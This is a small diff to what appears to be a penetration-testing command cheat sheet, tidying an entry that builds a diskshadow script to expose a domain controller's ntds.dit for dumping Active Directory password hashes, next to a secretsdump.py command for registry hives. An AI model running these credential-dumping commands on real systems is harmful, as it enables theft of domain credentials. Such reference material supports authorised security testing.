@@ -149,8 +149,7 @@ secretsdump.py -security security.hive -system system.hive LOCAL`
                         "description": "Dump AD hashes from ntds.dit on a DC (diskshadow)",
                         "command": `# Note: DCs only - a shadow copy makes ntds.dit readable
 
-# 1. Save the lines below (without the quotes) as script.txt (attacker machine)
-"""
+# 1. Save the lines below as script.txt (attacker machine)
 set verbose on
 set metadata C:\\Windows\\Temp\\meta.cab
 set context clientaccessible
@@ -160,7 +159,6 @@ add volume C: alias cdrive
 create
 expose %cdrive% E:
 end backup
-"""
 
 # 2. Convert it to Windows line endings, then upload it to the target
 unix2dos script.txt
